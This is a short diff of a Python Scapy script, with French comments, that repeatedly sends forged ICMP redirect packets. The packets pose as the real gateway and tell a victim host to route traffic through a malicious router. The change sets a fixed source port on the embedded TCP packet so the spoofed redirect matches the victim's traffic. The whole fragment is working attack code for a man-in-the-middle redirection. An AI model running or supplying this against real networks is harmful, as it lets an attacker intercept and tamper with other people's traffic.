@@ -33,7 +33,7 @@ def redirect():
     # type=5 (redirect), code=1 (redirect pour l'hote). gw = routeur malveillant.
     # Le paquet encapsule ip2 doit ressembler au trafic qui a declenche la redirection.
     pkt = IP(src=REAL_GW, dst=VICTIM) / ICMP(type=5, code=1, gw=MAL_GW) / \
-        IP(src=VICTIM, dst=DEST) / TCP(dport=PORT, flags="S")
+        IP(src=VICTIM, dst=DEST) / TCP(sport=44444, dport=PORT, flags="S")
     while not stop:
         send(pkt, verbose=0)
         time.sleep(0.5)
